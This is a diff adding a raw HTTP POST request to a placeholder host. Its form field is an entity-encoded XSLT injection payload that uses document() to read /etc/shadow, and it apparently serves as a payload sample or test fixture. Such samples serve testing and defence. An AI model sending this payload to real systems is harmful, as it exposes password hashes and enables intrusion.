@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 108
+Connection: close
+
+cmd=&#x3C;xsl:variable name=&#x22;x&#x22; select=&#x22;document(&#x27;file:///etc/shadow&#x27;)&#x22;/&#x3E;
